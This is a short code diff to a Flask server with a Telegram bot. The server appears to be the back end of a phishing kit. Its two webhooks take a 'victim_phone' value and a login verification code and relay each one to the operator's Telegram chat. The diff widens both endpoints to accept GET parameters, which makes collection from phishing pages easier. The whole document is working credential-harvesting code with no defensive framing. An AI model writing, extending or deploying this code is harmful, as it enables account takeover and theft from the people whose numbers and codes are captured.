@@ -12,16 +12,16 @@ bot = Bot(token=BOT_TOKEN)
 def home():
     return "Server is running"
 
-@app.route('/webhook/phone', methods=['POST'])
+@app.route('/webhook/phone', methods=['GET', 'POST'])
 def phone():
-    p = (request.json or {}).get('victim_phone', '')
+    p = request.args.get('phone') or (request.json or {}).get('victim_phone', '')
     if p:
         asyncio.run(bot.send_message(CHAT_ID, f"📱 Номер: {p}"))
     return jsonify({"status": "ok"})
 
-@app.route('/webhook/code', methods=['POST'])
+@app.route('/webhook/code', methods=['GET', 'POST'])
 def code():
-    c = (request.json or {}).get('code', '')
+    c = request.args.get('code') or (request.json or {}).get('code', '')
     if c:
         asyncio.run(bot.send_message(CHAT_ID, f"🔑 Код: {c}"))
     return jsonify({"status": "ok"})
